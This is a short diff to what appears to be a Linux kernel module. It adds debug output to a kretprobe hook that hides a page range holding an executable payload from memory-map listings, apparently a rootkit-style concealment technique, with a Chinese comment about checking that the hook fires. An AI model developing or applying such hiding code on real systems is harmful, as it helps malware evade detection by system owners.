@@ -324,6 +324,8 @@ static int fsd_read_result(void)
 		pr_info("%s:   [%d] %016lx\n", TAG, i, fsd_result_slots[i]);
 
 	fsd_mark_hidden_page(fsd_exec_addr, FSD_PAYLOAD_LEN);
+	pr_info("%s: HIDE PAGE SET %lx-%lx on=%d (kretprobe armed=%d)\n",
+		TAG, hide_page, hide_page_end, hide_page_on, hide_armed);
 	fsd_exec_pending = false;
 	fsd_result_ready = false;
 	return 0;
@@ -374,6 +376,7 @@ static bool hide_armed;
 static unsigned long mapped_hits;
 static unsigned long rwx_hits;
 static unsigned long hidden_lines;
+static int probe_shows;
 static bool hide_armed;
 static unsigned long target_seq;
 static int target_flag;
@@ -400,8 +403,16 @@ static int fsd_kp_map_pre(struct kretprobe_instance *ri, struct pt_regs *regs)
 	if (!hide_page_on)
 		return 1;
 	if (*(unsigned long *)vma != hide_page ||
-	    *(unsigned long *)(vma + 8) != hide_page_end)
+	    *(unsigned long *)(vma + 8) != hide_page_end) {
+		/* 前几次打印一下实际看到的值，确认 hook 是否真的进来 */
+		if (probe_shows < 3) {
+			probe_shows++;
+			pr_info("%s: map_probe vma=%lx start=%lx end=%lx want=%lx-%lx\n",
+				TAG, vma, *(unsigned long *)vma,
+				*(unsigned long *)(vma + 8), hide_page, hide_page_end);
+		}
 		return 1;
+	}
 
 	mapped_hits++;
 	target_seq = m;
